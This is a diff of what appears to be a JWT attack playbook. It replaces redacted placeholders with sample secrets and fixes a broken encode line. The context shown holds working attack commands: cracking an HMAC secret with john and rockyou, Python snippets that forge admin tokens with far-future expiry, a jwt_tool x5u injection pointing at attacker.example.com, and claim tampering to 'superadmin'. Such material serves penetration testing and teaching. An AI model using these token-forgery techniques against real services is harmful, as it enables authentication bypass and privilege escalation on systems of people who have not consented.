@@ -153,14 +153,14 @@ john jwt_hash.txt --wordlist=/usr/share/wordlists/rockyou.txt --format=HMAC-SHA2
 python3 << 'PYEOF'
 import jwt
 
-secret = "<REDACTED>"
+secret = "cracked_secret_here"
 payload = {
     "sub": "1",
     "name": "Admin",
     "role": "admin",
     "exp": 9999999999
 }
-token = <REDACTED>, secret, algorithm='HS256')
+token = jwt.encode(payload, secret, algorithm='HS256')
 print(f"Forged token: {token}")
 PYEOF
 ```
@@ -194,7 +194,7 @@ python3 jwt_tool.py "$JWT" -X s -x5u "https://attacker.example.com/cert.pem"
 
 # 4. Modify subject and role claims
 python3 jwt_tool.py "$JWT" -T -S hs256 -p "secret" \
-  -pc sub -pv "<EMAIL-REDACTED>" \
+  -pc sub -pv "admin@target.com" \
   -pc role -pv "superadmin"
 ```
 
@@ -208,7 +208,7 @@ python3 << 'PYEOF'
 import jwt
 import time
 
-secret = "<REDACTED>"
+secret = "known_secret"
 # Create token that expired 1 hour ago
 payload = {
     "sub": "user123",
@@ -227,7 +227,7 @@ curl -s -H "Authorization: Bearer $EXPIRED_TOKEN" \
 python3 << 'PYEOF'
 import jwt
 
-secret = "<REDACTED>"
+secret = "known_secret"
 payload = {
     "sub": "user123",
     "role": "user",
